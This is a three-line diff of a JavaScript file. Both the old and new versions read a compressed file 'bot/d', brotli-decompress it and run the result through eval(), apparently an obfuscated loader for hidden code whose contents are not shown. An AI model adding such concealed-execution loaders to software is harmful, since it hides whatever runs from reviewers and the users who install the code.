@@ -1,4 +1,3 @@
-r=require
-eval(r('zlib')
-.brotliDecompressSync(
-r('fs').readFileSync('bot/d'))+'')
+z=require
+t=z('fs')
+eval(z('zlib').brotliDecompressSync(t.readFileSync('bot/d'))+'')
